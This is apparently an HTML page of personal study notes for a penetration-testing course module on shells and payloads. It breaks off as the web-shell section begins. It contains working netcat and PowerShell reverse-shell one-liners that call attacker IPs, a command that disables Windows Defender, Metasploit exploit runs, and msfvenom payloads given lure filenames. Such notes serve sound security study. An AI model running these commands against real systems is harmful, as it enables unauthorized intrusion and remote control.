@@ -1,0 +1,596 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<title>CPTS Module 04 — Shells & Payloads</title>
+<style>
+  :root{
+    --bg:#0b0f14;
+    --panel:#121821;
+    --panel2:#161d29;
+    --border:#232c3a;
+    --green:#9dff2c;
+    --green-dim:#6fbf1f;
+    --text:#c9d3e0;
+    --text-dim:#8b97a8;
+    --white:#f2f6fb;
+    --blue:#5db2ff;
+    --orange:#ffab5e;
+    --red:#ff6b6b;
+    --mono: 'Consolas','SF Mono','Fira Code',monospace;
+  }
+  *{box-sizing:border-box;}
+  body{
+    margin:0; background:var(--bg); color:var(--text);
+    font-family:-apple-system,Segoe UI,Roboto,Arial,sans-serif;
+    line-height:1.55; font-size:15px;
+  }
+  .wrap{max-width:960px; margin:0 auto; padding:0 28px 80px;}
+  .cover{
+    background:linear-gradient(160deg,#0e1420,#0b0f14 60%);
+    border-bottom:3px solid var(--green);
+    padding:70px 28px 50px; text-align:left;
+  }
+  .cover .kicker{color:var(--green); font-family:var(--mono); letter-spacing:3px; font-size:13px; margin-bottom:14px;}
+  .cover h1{font-size:44px; color:var(--white); margin:0 0 6px; line-height:1.15;}
+  .cover .sub{color:var(--text-dim); font-size:17px; margin-bottom:36px;}
+  .meta-grid{display:grid; grid-template-columns:repeat(4,1fr); gap:18px; max-width:820px;}
+  .meta-grid div{border-left:2px solid var(--green-dim); padding-left:12px;}
+  .meta-grid .k{font-family:var(--mono); font-size:11px; color:var(--green); letter-spacing:2px;}
+  .meta-grid .v{color:var(--text); font-size:13.5px; margin-top:3px;}
+  .toc{padding:36px 28px; border-bottom:1px solid var(--border);}
+  .toc h2{color:var(--white); font-size:13px; letter-spacing:3px; font-family:var(--mono); margin-bottom:16px;}
+  .toc ol{columns:2; gap:32px; padding-left:20px; margin:0;}
+  .toc li{margin-bottom:8px; color:var(--text);}
+  .toc a{color:var(--text); text-decoration:none;}
+  .toc a:hover{color:var(--green);}
+
+  .section{padding:46px 0 10px; border-top:1px solid var(--border);}
+  .section-head{display:flex; align-items:center; gap:14px; margin-bottom:22px;}
+  .num{
+    background:var(--green); color:#0b0f14; font-family:var(--mono); font-weight:700;
+    font-size:13px; padding:5px 11px; border-radius:4px;
+  }
+  .section h2{color:var(--white); font-size:26px; margin:0;}
+  .section h3{color:var(--green); font-size:16px; margin:30px 0 10px; letter-spacing:0.3px;}
+  .section p{margin:10px 0;}
+  .lede{color:var(--text-dim); font-size:15px;}
+
+  code, .inline-code{
+    background:#1b2330; color:var(--green); font-family:var(--mono);
+    padding:1px 6px; border-radius:4px; font-size:0.9em;
+  }
+  pre{
+    background:#0e131b; border:1px solid var(--border); border-left:3px solid var(--green);
+    border-radius:6px; padding:14px 16px; overflow-x:auto; margin:10px 0 18px;
+    font-family:var(--mono); font-size:13px; color:#d7e6c9; line-height:1.5;
+  }
+  pre .prompt{color:var(--green);}
+  pre .comment{color:var(--text-dim);}
+  .code-label{
+    font-family:var(--mono); font-size:11px; color:var(--text-dim); letter-spacing:1.5px;
+    text-transform:uppercase; margin:18px 0 4px;
+  }
+
+  table{width:100%; border-collapse:collapse; margin:14px 0 22px; font-size:13.5px;}
+  th{
+    background:var(--panel2); color:var(--green); text-align:left; padding:9px 12px;
+    border:1px solid var(--border); font-family:var(--mono); font-size:12px; letter-spacing:0.5px;
+  }
+  td{padding:9px 12px; border:1px solid var(--border); color:var(--text); vertical-align:top;}
+  tr:nth-child(even) td{background:#0e131b;}
+
+  .callout{
+    border-radius:6px; padding:13px 16px; margin:16px 0; font-size:14px;
+    border:1px solid var(--border); display:flex; gap:10px;
+  }
+  .callout .ic{font-weight:700;}
+  .callout.tip{border-left:4px solid var(--green); background:rgba(157,255,44,0.06);}
+  .callout.tip .ic{color:var(--green);}
+  .callout.warn{border-left:4px solid var(--orange); background:rgba(255,171,94,0.07);}
+  .callout.warn .ic{color:var(--orange);}
+  .callout.info{border-left:4px solid var(--blue); background:rgba(93,178,255,0.06);}
+  .callout.info .ic{color:var(--blue);}
+  .callout.danger{border-left:4px solid var(--red); background:rgba(255,107,107,0.07);}
+  .callout.danger .ic{color:var(--red);}
+
+  .sim{
+    background:var(--panel); border:1px solid var(--border); border-radius:8px;
+    padding:20px 22px; margin:18px 0 26px;
+  }
+  .sim .sim-title{color:var(--white); font-weight:600; margin-bottom:2px;}
+  .sim .sim-cmd{font-family:var(--mono); color:var(--green-dim); font-size:12.5px; margin-bottom:16px;}
+  .sim .cols{display:flex; justify-content:space-between; font-family:var(--mono); font-size:11px;
+    letter-spacing:2px; color:var(--text-dim); margin-bottom:10px; border-bottom:1px dashed var(--border); padding-bottom:6px;}
+  .step{display:flex; align-items:center; gap:10px; margin:9px 0; font-family:var(--mono); font-size:12.5px;}
+  .step .t{width:60px; color:var(--text-dim); flex-shrink:0;}
+  .chip{padding:3px 9px; border-radius:5px; font-size:12px; flex-shrink:0;}
+  .chip.a{background:rgba(93,178,255,0.14); color:var(--blue); border:1px solid #1f4e7a;}
+  .chip.b{background:rgba(255,171,94,0.14); color:var(--orange); border:1px solid #7a4e1f;}
+  .step .desc{color:var(--text); font-size:12.5px;}
+  .step .arrow{color:var(--text-dim); flex-shrink:0;}
+  .verdict{
+    margin-top:14px; padding:10px 14px; border-radius:5px; background:#0e1b0c;
+    border:1px solid #2a4a1c; color:var(--green); font-family:var(--mono); font-size:12.5px;
+  }
+
+  .cheat-final{padding:46px 0 60px;}
+  .footer-note{color:var(--text-dim); font-size:12px; text-align:center; padding:30px 0; border-top:1px solid var(--border);}
+  ul{padding-left:20px;}
+  li{margin:5px 0;}
+  .two-col{display:grid; grid-template-columns:1fr 1fr; gap:20px;}
+  @media (max-width:700px){.two-col{grid-template-columns:1fr;} .meta-grid{grid-template-columns:1fr 1fr;} .toc ol{columns:1;}}
+</style>
+</head>
+<body>
+
+<div class="cover">
+  <div class="wrap" style="padding:0;">
+    <div class="kicker">CPTS · MODULE 04</div>
+    <h1>SHELLS &amp; PAYLOADS</h1>
+    <div class="sub">Field Reference, Cheat Sheet &amp; Attack Simulation Guide</div>
+    <div class="meta-grid">
+      <div><div class="k">TRACK</div><div class="v">Certified Penetration Testing Specialist</div></div>
+      <div><div class="k">FOCUS</div><div class="v">Bind/Reverse Shells · Payloads · MSF · Web Shells</div></div>
+      <div><div class="k">FORMAT</div><div class="v">Cheat Sheet + Deep-Dive + Simulations</div></div>
+      <div><div class="k">SOURCE</div><div class="v">Personal notes, compiled from HTB Academy course</div></div>
+    </div>
+  </div>
+</div>
+
+<div class="wrap">
+<div class="toc">
+  <h2>CONTENTS</h2>
+  <ol>
+    <li><a href="#s1">Shell &amp; Payload Mindset</a></li>
+    <li><a href="#s2">Anatomy of a Shell</a></li>
+    <li><a href="#s3">Bind Shells</a></li>
+    <li><a href="#s4">Reverse Shells</a></li>
+    <li><a href="#s5">One-Liner Anatomy</a></li>
+    <li><a href="#s6">Metasploit &amp; MSFvenom</a></li>
+    <li><a href="#s7">Windows Target Operations</a></li>
+    <li><a href="#s8">Linux Target Operations</a></li>
+    <li><a href="#s9">Web Shells</a></li>
+    <li><a href="#s10">Detection, Evasion &amp; C2</a></li>
+    <li><a href="#s11">Master Cheat Sheet</a></li>
+  </ol>
+</div>
+
+<!-- ================= SECTION 01 ================= -->
+<div class="section" id="s1">
+  <div class="section-head"><span class="num">01</span><h2>Shell &amp; Payload Mindset</h2></div>
+  <p class="lede">A <b>shell</b> is the interface (Bash, Zsh, cmd, PowerShell) that lets a user issue instructions to an OS and see the output. A <b>payload</b> is the code that carries out an action once delivered. In offensive security, popping/catching/dropping into a shell means you've turned a vulnerability into interactive control of the target's OS.</p>
+
+  <h3>Why a shell matters</h3>
+  <ul>
+    <li>It's the gateway to everything that comes after initial access: privilege escalation, pivoting, file transfer, persistence.</li>
+    <li>CLI access is quieter than a GUI session (VNC/RDP) — fewer visual artifacts, faster to automate, easier to script.</li>
+    <li>No shell = very limited ability to move further on a target.</li>
+  </ul>
+
+  <h3>Three lenses on "shell"</h3>
+  <table>
+    <tr><th>Perspective</th><th>Meaning</th></tr>
+    <tr><td>Computing</td><td>The text-based userland environment for administering a host (Bash, Zsh, cmd, PowerShell).</td></tr>
+    <tr><td>Exploitation &amp; Security</td><td>The interactive access gained after exploiting a vulnerability or bypassing a control — e.g. landing a cmd prompt via EternalBlue.</td></tr>
+    <tr><td>Web</td><td>A script (often delivered via a file-upload flaw) that lets an attacker issue OS commands through a browser — a <i>web shell</i>.</td></tr>
+  </table>
+
+  <h3>What "payload" means depending on context</h3>
+  <table>
+    <tr><th>Context</th><th>Definition</th></tr>
+    <tr><td>Networking</td><td>The encapsulated data portion of a packet.</td></tr>
+    <tr><td>Basic computing</td><td>The action-defining part of an instruction, stripped of headers/protocol info.</td></tr>
+    <tr><td>Programming</td><td>The data carried by a language instruction.</td></tr>
+    <tr><td>Exploitation &amp; Security</td><td>Code crafted to exploit a vulnerability — can describe anything from a one-line reverse shell to ransomware.</td></tr>
+  </table>
+
+  <div class="callout tip"><span class="ic">✦</span><span>Mindset carried over from Nmap module: get past the "vague location" level of detail. A payload is just instructions — understand what each line actually does instead of copy-pasting blindly.</span></div>
+</div>
+
+<!-- ================= SECTION 02 ================= -->
+<div class="section" id="s2">
+  <div class="section-head"><span class="num">02</span><h2>Anatomy of a Shell</h2></div>
+  <p>A command-line interface = <b>OS</b> + <b>terminal emulator</b> (the window/app) + <b>command language interpreter</b> (the program parsing what you type). Knowing which interpreter is running on a target tells you which syntax and one-liners will actually work.</p>
+
+  <h3>Common terminal emulators</h3>
+  <table>
+    <tr><th>Emulator</th><th>OS</th></tr>
+    <tr><td>Windows Terminal / cmder / PuTTY</td><td>Windows</td></tr>
+    <tr><td>kitty / Alacritty</td><td>Cross-platform</td></tr>
+    <tr><td>xterm / GNOME Terminal / MATE / Konsole</td><td>Linux</td></tr>
+    <tr><td>Terminal / iTerm2</td><td>macOS</td></tr>
+  </table>
+
+  <h3>Identifying the interpreter on a live session</h3>
+  <div class="code-label">Via process list</div>
+<pre><span class="prompt">$</span> ps
+  PID TTY          TIME CMD
+ 4232 pts/1    00:00:00 bash</pre>
+  <div class="code-label">Via environment variable</div>
+<pre><span class="prompt">$</span> env
+SHELL=/bin/bash</pre>
+
+  <div class="callout info"><span class="ic">ℹ</span><span>A terminal emulator is not married to one language — the same MATE terminal window can run Bash or PowerShell (pwsh) side by side. What matters on a target is whichever interpreter is actually installed and reachable.</span></div>
+</div>
+
+<!-- ================= SECTION 03 ================= -->
+<div class="section" id="s3">
+  <div class="section-head"><span class="num">03</span><h2>Bind Shells</h2></div>
+  <p>With a <b>bind shell</b>, the target starts a listener and the attacker connects <i>in</i> to it.</p>
+
+  <h3>Why bind shells are hard to rely on</h3>
+  <ul>
+    <li>Requires a listener to already exist on the target (or a way to start one).</li>
+    <li>Perimeter firewalls / NAT+PAT typically block unsolicited inbound connections.</li>
+    <li>Host-based firewalls (Windows &amp; Linux) usually block inbound connections not tied to a trusted app.</li>
+  </ul>
+
+  <div class="code-label">Server (target) — bind a Bash shell to a TCP socket with Netcat</div>
+<pre><span class="prompt">target$</span> rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&amp;1 | nc -l 10.129.41.200 7777 &gt; /tmp/f</pre>
+  <div class="code-label">Client (attacker) — connect to the bind shell</div>
+<pre><span class="prompt">$</span> nc -nv 10.129.41.200 7777</pre>
+
+  <div class="sim">
+    <div class="sim-title">Bind Shell — Attacker Connects In</div>
+    <div class="sim-cmd">nc -nv &lt;target&gt; 7777  (target already has a listener running)</div>
+    <div class="cols"><span>ATTACKER</span><span>TARGET</span></div>
+    <div class="step"><span class="t">t0</span><span class="chip a">ATTACKER</span><span class="arrow">— TCP SYN →</span><span class="chip b">TARGET:7777</span><span class="desc">connecting to the listener nc already bound on the target</span></div>
+    <div class="step"><span class="t">t0+ε</span><span class="chip b">TARGET</span><span class="arrow">— SYN/ACK →</span><span class="chip a">ATTACKER</span><span class="desc">listener accepts</span></div>
+    <div class="step"><span class="t">t1</span><span class="chip a">ATTACKER</span><span class="arrow">↔ shell I/O ↔</span><span class="chip b">TARGET</span><span class="desc">Bash bound to the socket via mkfifo — full interactive session</span></div>
+    <div class="verdict">VERDICT: works, but only if the target's inbound firewall/NAT lets the attacker reach that port — the weak point of bind shells.</div>
+  </div>
+
+  <div class="callout warn"><span class="ic">⚠</span><span>This lab exercise assumes no firewalls/NAT/IDS in the way. Real engagements rarely offer that — which is exactly why reverse shells are used far more often in practice.</span></div>
+</div>
+
+<!-- ================= SECTION 04 ================= -->
+<div class="section" id="s4">
+  <div class="section-head"><span class="num">04</span><h2>Reverse Shells</h2></div>
+  <p>With a <b>reverse shell</b>, the attacker starts the listener and the <i>target</i> initiates the outbound connection — flipping client/server roles from a bind shell. Outbound connections are far more likely to be allowed than inbound ones, which is why reverse shells are the default choice on most engagements.</p>
+
+  <div class="code-label">Attacker — start the listener (common port 443 to blend with normal HTTPS traffic)</div>
+<pre><span class="prompt">$</span> sudo nc -lvnp 443</pre>
+  <div class="code-label">Target (Windows) — PowerShell reverse shell one-liner</div>
+<pre>powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('10.10.14.158',443);$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&amp;1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '&gt; ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()"</pre>
+
+  <div class="sim">
+    <div class="sim-title">Reverse Shell — Target Connects Out</div>
+    <div class="sim-cmd">nc -lvnp 443 (attacker) ← PowerShell TCPClient one-liner (target)</div>
+    <div class="cols"><span>TARGET</span><span>ATTACKER</span></div>
+    <div class="step"><span class="t">t0</span><span class="chip b">TARGET</span><span class="arrow">— TCP SYN →</span><span class="chip a">ATTACKER:443</span><span class="desc">outbound connection — usually allowed, since 443 looks like normal HTTPS egress</span></div>
+    <div class="step"><span class="t">t0+ε</span><span class="chip a">ATTACKER</span><span class="arrow">— SYN/ACK →</span><span class="chip b">TARGET</span><span class="desc">listener catches the callback</span></div>
+    <div class="step"><span class="t">t1</span><span class="chip a">ATTACKER</span><span class="arrow">↔ PS I/O ↔</span><span class="chip b">TARGET</span><span class="desc">$stream.Read / .Write loop pipes commands and Invoke-Expression output both ways</span></div>
+    <div class="verdict">VERDICT: 443/tcp reverse — much likelier to succeed than a bind shell, but a deep-packet-inspecting firewall can still flag unencrypted shell traffic on a "trusted" port.</div>
+  </div>
+
+  <h3>What actually happened when this was first attempted</h3>
+<pre>At line:1 char:1
++ $client = New-Object System.Net.Sockets.TCPClient('10.10.14.158',443) ...
+This script contains malicious content and has been blocked by your antivirus software.</pre>
+  <p>Windows Defender caught the raw one-liner. For lab purposes it can be disabled to continue the walkthrough:</p>
+<pre>PS C:\Users\htb-student&gt; Set-MpPreference -DisableRealtimeMonitoring $true</pre>
+  <div class="callout danger"><span class="ic">✖</span><span>Disabling AV is a lab-only convenience. On a real engagement, AV/EDR evasion is a separate, deliberate skill set (obfuscation, encoding, staged loaders) — never assume you can just switch defenses off.</span></div>
+</div>
+
+<!-- ================= SECTION 05 ================= -->
+<div class="section" id="s5">
+  <div class="section-head"><span class="num">05</span><h2>One-Liner Anatomy</h2></div>
+  <p>Copy-pasted one-liners are only useful once you understand every clause — that's what lets you adapt them when a target's environment doesn't match the textbook case.</p>
+
+  <h3>Netcat/Bash reverse shell, piece by piece</h3>
+<pre>rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2&gt;&amp;1 | nc 10.10.14.12 7777 &gt; /tmp/f</pre>
+  <table>
+    <tr><th>Clause</th><th>What it does</th></tr>
+    <tr><td><code>rm -f /tmp/f</code></td><td>Deletes any stale named-pipe file first (<code>-f</code> ignores it if missing).</td></tr>
+    <tr><td><code>mkfifo /tmp/f</code></td><td>Creates a FIFO (named pipe) — a file that streams data between processes.</td></tr>
+    <tr><td><code>cat /tmp/f |</code></td><td>Reads from the pipe and feeds it into the next command's stdin.</td></tr>
+    <tr><td><code>/bin/bash -i 2&gt;&amp;1 |</code></td><td>Interactive Bash (<code>-i</code>); redirects stderr(2) into stdout(1) so both travel down the same pipe.</td></tr>
+    <tr><td><code>nc 10.10.14.12 7777 &gt; /tmp/f</code></td><td>Connects to the attacker and writes whatever comes back into the FIFO — completing the loop that serves Bash over the socket.</td></tr>
+  </table>
+
+  <h3>PowerShell TCP reverse shell, piece by piece</h3>
+  <table>
+    <tr><th>Clause</th><th>What it does</th></tr>
+    <tr><td><code>powershell -nop -c "..."</code></td><td>Runs powershell.exe with no profile, executing the quoted script block — handy from a plain cmd.exe RCE.</td></tr>
+    <tr><td><code>$client = New-Object ...TCPClient(ip,port)</code></td><td>Opens a .NET TCP client to the attacker.</td></tr>
+    <tr><td><code>$stream = $client.GetStream()</code></td><td>Grabs the network stream object for reading/writing.</td></tr>
+    <tr><td><code>[byte[]]$bytes = 0..65535|%{0}</code></td><td>Allocates an empty 65,535-byte buffer.</td></tr>
+    <tr><td><code>while(($i = $stream.Read(...)) -ne 0)</code></td><td>Loops, reading whatever the attacker sends.</td></tr>
+    <tr><td><code>$data = (...ASCIIEncoding).GetString(...)</code></td><td>Decodes the raw bytes into ASCII text (the attacker's command).</td></tr>
+    <tr><td><code>$sendback = (iex $data 2&gt;&amp;1 | Out-String)</code></td><td><code>Invoke-Expression</code> actually runs the command locally; errors and output both get captured.</td></tr>
+    <tr><td><code>$sendback2 = $sendback + 'PS ' + (pwd).Path + '&gt; '</code></td><td>Rebuilds a fake <code>PS C:\path&gt;</code> prompt to send back.</td></tr>
+    <tr><td><code>$stream.Write(...); $stream.Flush()</code></td><td>Sends the encoded response back to the attacker and flushes the buffer.</td></tr>
+    <tr><td><code>$client.Close()</code></td><td>Tears down the TCP connection when the loop ends.</td></tr>
+  </table>
+
+  <div class="callout tip"><span class="ic">✦</span><span>The one-liner is just an inline version of a full script — see the Nishang project's <code>Invoke-PowerShellTcp</code> for the same logic written as a reusable <code>.ps1</code> function supporting both <code>-Reverse</code> and <code>-Bind</code> modes.</span></div>
+</div>
+
+<!-- ================= SECTION 06 ================= -->
+<div class="section" id="s6">
+  <div class="section-head"><span class="num">06</span><h2>Metasploit &amp; MSFvenom</h2></div>
+  <p><b>Metasploit</b> (Rapid7) is an attack framework that packages exploit code, payloads, and delivery logic behind a consistent module interface. <b>MSFvenom</b> is its standalone payload generator for cases where you need a standalone file rather than a live exploit chain.</p>
+
+  <h3>Core msfconsole workflow</h3>
+<pre><span class="prompt">$</span> sudo msfconsole
+msf6 &gt; search smb
+msf6 &gt; use 56                     <span class="comment"># selects a module by its search index</span>
+msf6 exploit(windows/smb/psexec) &gt; options
+msf6 exploit(windows/smb/psexec) &gt; set RHOSTS &lt;target&gt;
+msf6 exploit(windows/smb/psexec) &gt; set LHOST &lt;attacker&gt;
+msf6 exploit(windows/smb/psexec) &gt; exploit</pre>
+  <p>A module path decodes as <code>type/platform/service/tool</code> — e.g. <code>exploit/windows/smb/psexec</code> is an exploit, targeting Windows, over SMB, using the psexec technique. Once a session lands you get a <code>meterpreter &gt;</code> prompt; <code>shell</code> drops you into the native cmd/PowerShell underneath it.</p>
+
+  <h3>Case study: MS17-010 (EternalBlue)</h3>
+<pre>msf6 &gt; use auxiliary/scanner/smb/smb_ms17_010
+msf6 auxiliary(scanner/smb/smb_ms17_010) &gt; set RHOSTS 10.129.201.97
+msf6 auxiliary(scanner/smb/smb_ms17_010) &gt; run
+[+] Host is likely VULNERABLE to MS17-010!
+
+msf6 &gt; use exploit/windows/smb/ms17_010_psexec
+msf6 exploit(...) &gt; set RHOSTS 10.129.201.97
+msf6 exploit(...) &gt; set LHOST 10.10.14.12
+msf6 exploit(...) &gt; exploit
+[+] Overwrite complete... SYSTEM session obtained!
+meterpreter &gt; getuid
+Server username: NT AUTHORITY\SYSTEM</pre>
+
+  <h3>Staged vs. stageless payloads</h3>
+  <table>
+    <tr><th></th><th>Staged</th><th>Stageless</th></tr>
+    <tr><td>Naming pattern</td><td><code>linux/x86/shell/reverse_tcp</code> — extra <code>/</code> segment after the shell type</td><td><code>linux/x64/shell_reverse_tcp</code> — shell type and transport fused with <code>_</code></td></tr>
+    <tr><td>Delivery</td><td>Sends a small stager first, which then pulls the rest over the network</td><td>Sent whole, in one shot</td></tr>
+    <tr><td>Best for</td><td>Small initial footprint when memory is tight</td><td>Low-bandwidth/high-latency links, or when less on-the-wire chatter helps evasion</td></tr>
+  </table>
+
+  <div class="sim">
+    <div class="sim-title">Staged vs. Stageless Delivery</div>
+    <div class="sim-cmd">windows/meterpreter/reverse_tcp  vs.  windows/meterpreter_reverse_tcp</div>
+    <div class="cols"><span>STAGED</span><span>STAGELESS</span></div>
+    <div class="step"><span class="t">t0</span><span class="chip b">TARGET</span><span class="arrow">← small stager →</span><span class="chip a">ATTACKER</span><span class="desc">tiny first-stage payload executes, calls home for the rest</span></div>
+    <div class="step"><span class="t">t1</span><span class="chip b">TARGET</span><span class="arrow">← full Meterpreter DLL →</span><span class="chip a">ATTACKER</span><span class="desc">remainder streamed and reflectively loaded in memory</span></div>
+    <div class="step"><span class="t">t0</span><span class="chip b">TARGET</span><span class="arrow">← entire payload in one connection →</span><span class="chip a">ATTACKER</span><span class="desc">stageless: everything travels together, no second fetch</span></div>
+    <div class="verdict">VERDICT: staged = smaller footprint / more moving parts to detect across two phases. Stageless = one shot, fewer network events, often the better pick for finicky links or stealth.</div>
+  </div>
+
+  <h3>Building a payload with msfvenom</h3>
+<pre><span class="prompt">$</span> msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.113 LPORT=443 -f elf &gt; createbackup.elf</pre>
+  <table>
+    <tr><th>Flag</th><th>Meaning</th></tr>
+    <tr><td><code>-p</code></td><td>Payload to build.</td></tr>
+    <tr><td><code>linux/x64/shell_reverse_tcp</code></td><td>Stageless Linux x64 TCP reverse shell.</td></tr>
+    <tr><td><code>LHOST / LPORT</code></td><td>Callback address the executed payload will dial.</td></tr>
+    <tr><td><code>-f elf</code></td><td>Output format (elf, exe, raw, php, etc.).</td></tr>
+    <tr><td><code>&gt; file</code></td><td>Output filename — pick something innocuous a user might actually open.</td></tr>
+  </table>
+  <p>Same idea for Windows, just a different platform/format: <code>msfvenom -p windows/shell_reverse_tcp LHOST=10.10.14.113 LPORT=443 -f exe &gt; BonusCompensationPlan.exe</code>. Without encoding, an unpacked EXE like this is trivially caught by Defender — it only works if AV is off or the file is otherwise obfuscated.</p>
+</div>
+
+<!-- ================= SECTION 07 ================= -->
+<div class="section" id="s7">
+  <div class="section-head"><span class="num">07</span><h2>Windows Target Operations</h2></div>
+
+  <h3>Quick OS fingerprinting</h3>
+  <table>
+    <tr><th>Signal</th><th>How to read it</th></tr>
+    <tr><td>ICMP TTL</td><td>~128 (or just under) commonly indicates Windows; ~64 commonly indicates Linux/Unix.</td></tr>
+    <tr><td><code>nmap -O</code></td><td>OS-fingerprint scan against TCP/IP stack quirks — cross-check with <code>-A -Pn</code> if results are thin.</td></tr>
+    <tr><td>Banner grabbing</td><td><code>nmap --script banner.nse</code> or manual <code>nc</code> — reveals service banners (e.g. VMware auth daemon) worth researching individually.</td></tr>
+  </table>
+
+  <h3>Prominent Windows vulnerabilities worth recognizing by name</h3>
+  <table>
+    <tr><th>Name</th><th>Why it matters</th></tr>
+    <tr><td>MS08-067</td><td>SMB flaw so reliable that Conficker and Stuxnet both weaponized it.</td></tr>
+    <tr><td>EternalBlue (MS17-010)</td><td>NSA-leaked SMBv1 RCE; powered WannaCry &amp; NotPetya; still found on unpatched hosts.</td></tr>
+    <tr><td>PrintNightmare</td><td>RCE in the Print Spooler; a low-priv shell + driver install can escalate to SYSTEM.</td></tr>
+    <tr><td>BlueKeep (CVE-2019-0708)</td><td>Pre-auth RDP RCE affecting Windows 2000 through Server 2008 R2.</td></tr>
+    <tr><td>SIGRed (CVE-2020-1350)</td><td>Windows DNS server flaw that can yield Domain Admin.</td></tr>
+    <tr><td>SeriousSAM (CVE-2021-36934)</td><td>Over-permissive ACLs on SAM-related files/shadow copies leak credential material.</td></tr>
+    <tr><td>Zerologon (CVE-2020-1472)</td><td>Netlogon crypto flaw — full DC compromise in as few as ~256 guesses, seconds to execute.</td></tr>
+  </table>
+
+  <h3>Windows payload file types</h3>
+  <table>
+    <tr><th>Type</th><th>Use</th></tr>
+    <tr><td>DLL</td><td>Shared library — hijacking or injecting one can escalate to SYSTEM / bypass UAC.</td></tr>
+    <tr><td>BAT</td><td>Text-based DOS batch script — simple automated command chains, connect-back helpers.</td></tr>
+    <tr><td>VBS</td><td>Legacy client-side scripting — still shows up in phishing/macro attacks.</td></tr>
+    <tr><td>MSI</td><td>Windows Installer package; run via <code>msiexec</code> for an elevated reverse shell path.</td></tr>
+    <tr><td>PowerShell (.ps1)</td><td>Native .NET-based scripting/shell — the most flexible option on modern Windows.</td></tr>
+  </table>
+
+  <h3>cmd vs PowerShell — when to pick which</h3>
+  <div class="two-col">
+    <div>
+      <h3 style="margin-top:0;">Use cmd when…</h3>
+      <ul>
+        <li>Target is old enough to lack PowerShell (pre-Win7).</li>
+        <li>You only need basic interaction.</li>
+        <li>Execution Policy could block scripts.</li>
+        <li>You want less logging left behind (cmd doesn't keep session history the way PowerShell does).</li>
+      </ul>
+    </div>
+    <div>
+      <h3 style="margin-top:0;">Use PowerShell when…</h3>
+      <ul>
+        <li>You want cmdlets or custom .NET-based scripts.</li>
+        <li>You need .NET objects, not just text streams.</li>
+        <li>Stealth is a lesser concern than capability.</li>
+        <li>Target integrates with cloud services.</li>
+      </ul>
+    </div>
+  </div>
+  <div class="callout info"><span class="ic">ℹ</span><span><b>WSL / PowerShell Core</b> are worth remembering as blind spots: traffic from a WSL instance historically isn't parsed by the Windows Firewall or Defender the same way native traffic is.</span></div>
+
+  <h3>Payload generation &amp; transfer resources</h3>
+  <table>
+    <tr><th>Resource</th><th>Use</th></tr>
+    <tr><td>MSFVenom / Metasploit</td><td>OS-agnostic payload generation and exploitation, all in one.</td></tr>
+    <tr><td>PayloadsAllTheThings</td><td>Community cheat sheets for payload generation and file transfer one-liners.</td></tr>
+    <tr><td>Mythic</td><td>Alternative C2 framework to Metasploit.</td></tr>
+    <tr><td>Nishang</td><td>Offensive PowerShell script/implant collection.</td></tr>
+    <tr><td>Darkarmour</td><td>Generates obfuscated Windows binaries.</td></tr>
+    <tr><td>Impacket</td><td>Python toolkit for psexec/smbclient/wmi-style protocol interaction and SMB hosting.</td></tr>
+  </table>
+</div>
+
+<!-- ================= SECTION 08 ================= -->
+<div class="section" id="s8">
+  <div class="section-head"><span class="num">08</span><h2>Linux Target Operations</h2></div>
+  <p>Before attacking a Linux host, size up: distro, available interpreters, the box's role, what it's hosting, and any known CVEs against that stack.</p>
+
+  <h3>Case study: rConfig 3.9.6 (exploited via Metasploit)</h3>
+<pre><span class="prompt">$</span> nmap -sC -sV 10.129.201.101
+<span class="comment"># reveals Apache/PHP/CentOS + an rConfig login page at version 3.9.6</span>
+
+msf6 &gt; search rconfig
+msf6 &gt; use exploit/linux/http/rconfig_vendors_auth_file_upload_rce
+msf6 exploit(...) &gt; exploit
+[+] We successfully logged in!
+[*] Uploading file '...php' containing the payload...
+[*] Meterpreter session 1 opened
+meterpreter &gt; shell</pre>
+  <p>The exploit authenticates to the rConfig web app, uploads a PHP payload, triggers it, then deletes the file behind itself — leaving a Meterpreter session.</p>
+
+  <h3>Upgrading a limited (non-TTY) shell</h3>
+  <p>A raw shell dropped by a web-triggered payload is usually a non-interactive "jail" shell — no prompt, and commands like <code>su</code>/<code>sudo</code> may misbehave. Spawn a real TTY once Python (or another interpreter) is confirmed present:</p>
+<pre><span class="prompt">$</span> which python
+<span class="prompt">$</span> python -c 'import pty; pty.spawn("/bin/sh")'
+sh-4.2$ whoami</pre>
+
+  <h3>Cheat sheet — spawning a shell from whatever's on the box</h3>
+  <table>
+    <tr><th>Available tool</th><th>Command</th></tr>
+    <tr><td>Bourne shell</td><td><code>/bin/sh -i</code></td></tr>
+    <tr><td>Perl</td><td><code>perl -e 'exec "/bin/sh";'</code></td></tr>
+    <tr><td>Ruby</td><td><code>ruby: exec "/bin/sh"</code></td></tr>
+    <tr><td>Lua</td><td><code>lua: os.execute('/bin/sh')</code></td></tr>
+    <tr><td>AWK</td><td><code>awk 'BEGIN {system("/bin/sh")}'</code></td></tr>
+    <tr><td>find (via awk)</td><td><code>find / -name nameoffile -exec /bin/awk 'BEGIN {system("/bin/sh")}' \;</code></td></tr>
+    <tr><td>find (direct exec)</td><td><code>find . -exec /bin/sh \; -quit</code></td></tr>
+    <tr><td>Vim</td><td><code>vim -c ':!/bin/sh'</code> or inside Vim: <code>:set shell=/bin/sh</code> then <code>:shell</code></td></tr>
+  </table>
+
+  <h3>Sanity-check your permissions once you land</h3>
+<pre><span class="prompt">$</span> ls -la &lt;path/to/file&gt;
+<span class="prompt">$</span> sudo -l</pre>
+  <div class="callout warn"><span class="ic">⚠</span><span><code>sudo -l</code> needs a properly interactive shell to return output reliably — run it only after upgrading to a full TTY.</span></div>
+</div>
+
+<!-- ================= SECTION 09 ================= -->
+<div class="section" id="s9">
+  <div class="section-head"><span class="num">09</span><h2>Web Shells</h2></div>
